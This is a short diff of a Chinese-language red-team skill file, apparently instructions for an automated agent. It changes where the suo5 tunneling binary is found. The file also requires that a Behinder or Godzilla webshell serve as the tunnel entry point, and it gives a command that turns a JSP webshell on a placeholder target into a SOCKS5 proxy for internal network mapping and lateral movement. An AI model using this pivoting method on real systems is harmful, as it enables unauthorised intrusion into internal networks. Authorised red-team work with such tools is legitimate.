@@ -13,11 +13,11 @@ enabled: true
 > 然后才谈内网测绘与横向。**没有隧道就不要手搓内网探测脚本**——手搓既慢又容易把入口打死。
 > 隧道入口的 WebShell 必须是冰蝎马/哥斯拉马（见技能 `webshell-toolkit`），否则用户无法复用。
 
-二进制：`$DSH_HOME/redteam/toolkit/suo5/suo5-linux-amd64`（v2.2.0，静态 Go，无依赖）
+二进制：`suo5`（`/usr/bin/suo5`，v2.2.0，静态 Go，无依赖）。传到目标时用同名文件。
 
 ## 建立隧道
 ```bash
-SUO5=$DSH_HOME/redteam/toolkit/suo5/suo5-linux-amd64
+SUO5=suo5
 
 # 1) 用 WebShell 作为隧道端点（HTTP 型）
 $SUO5 -t "https://target.example.com/upload/x.jsp" -l 127.0.0.1:1080 -m socks5
